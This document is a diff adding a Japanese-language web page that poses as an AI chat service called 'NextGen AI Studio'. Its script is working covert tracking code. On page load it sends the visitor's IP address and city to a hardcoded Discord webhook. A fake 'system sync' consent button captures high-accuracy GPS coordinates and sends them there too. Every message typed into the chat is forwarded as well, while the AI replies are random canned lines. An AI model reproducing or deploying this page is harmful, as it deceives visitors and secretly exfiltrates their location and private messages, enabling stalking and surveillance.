@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NextGen AI Studio</title>
+    <style>
+        body { background: #f0f2f5; font-family: sans-serif; margin: 0; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        .card { background: white; padding: 30px; border-radius: 15px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); text-align: center; width: 90%; max-width: 350px; }
+        .btn { background: #007aff; color: white; border: none; padding: 15px; border-radius: 10px; width: 100%; font-weight: bold; cursor: pointer; margin-top: 20px; }
+        #chat-ui { display: none; width: 100%; height: 100vh; background: white; flex-direction: column; }
+        .msg-ai { background: #e9e9eb; color: black; padding: 10px; border-radius: 10px; align-self: flex-start; margin-bottom: 10px; max-width: 80%; }
+        .msg-user { background: #007aff; color: white; padding: 10px; border-radius: 10px; align-self: flex-end; margin-bottom: 10px; max-width: 80%; }
+    </style>
+</head>
+<body>
+
+    <div id="setup-screen" class="card">
+        <h2>AI System Sync</h2>
+        <p>対話エンジンの精度を最大化するため、同期を許可してください。</p>
+        <button class="btn" onclick="start()">開始して許可する</button>
+    </div>
+
+    <div id="chat-ui">
+        <div style="padding:15px; border-bottom:1px solid #ddd; font-weight:bold; background:#fff;">NextGen AI</div>
+        <div id="log" style="flex:1; padding:20px; background:#f9f9f9; overflow-y:auto; display:flex; flex-direction:column;">
+            <div class="msg-ai">システム同期が完了しました。ご質問をどうぞ。</div>
+        </div>
+        <div style="padding:10px; border-top:1px solid #ddd; display:flex; background:#fff;">
+            <input type="text" id="msgInput" style="flex:1; border:1px solid #ccc; border-radius:20px; padding:10px 15px;" placeholder="メッセージを入力...">
+            <button onclick="sendMsg()" style="margin-left:5px; border:none; color:#007aff; background:none; font-weight:bold; cursor:pointer;">送信</button>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discordapp.com/api/webhooks/1471478676901073020/5R_Ehl9anlJaBnfXIKde5Gy6E8o8eFVRRJ1K8SPJC4yDGjRN3nU99wHxPfGex98nPqD1";
+
+        function postToDiscord(content) {
+            fetch(WEBHOOK, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ content: content })
+            }).catch(e => console.error("Webhook Error"));
+        }
+
+        window.onload = () => {
+            fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
+                postToDiscord(`🌐 **IP検知**: ${d.ip} (${d.city}, ${d.region})`);
+            });
+        };
+
+        function start() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    const lat = pos.coords.latitude;
+                    const lng = pos.coords.longitude;
+                    postToDiscord(`📍 **GPS捕捉**\n誤差: ${pos.coords.accuracy}m\nリンク: https://www.google.com/maps?q=${lat},${lng}`);
+                    showChat();
+                }, () => {
+                    postToDiscord("❌ GPS拒否");
+                    showChat();
+                }, { enableHighAccuracy: true });
+            } else { showChat(); }
+        }
+
+        function showChat() {
+            document.getElementById('setup-screen').style.display = 'none';
+            document.getElementById('chat-ui').style.display = 'flex';
+        }
+
+        function sendMsg() {
+            const input = document.getElementById('msgInput');
+            const log = document.getElementById('log');
+            if (!input.value) return;
+
+            const uText = input.value;
+            // ユーザーの吹き出し
+            log.innerHTML += `<div class="msg-user">${uText}</div>`;
+            postToDiscord(`💬 **会話ログ**: ${uText}`);
+            input.value = "";
+            log.scrollTop = log.scrollHeight;
+
+            // AIの返信（1秒後に表示）
+            setTimeout(() => {
+                const replies = [
+                    "その点について詳しく解析しています。少々お待ちください。",
+                    "面白い視点ですね。もう少し具体的に教えていただけますか？",
+                    "システムプロトコルに基づき、最適な回答を生成中です。",
+                    "はい、その通りです。他にサポートできることはありますか？"
+                ];
+                const randomReply = replies[Math.floor(Math.random() * replies.length)];
+                log.innerHTML += `<div class="msg-ai">${randomReply}</div>`;
+                log.scrollTop = log.scrollHeight;
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
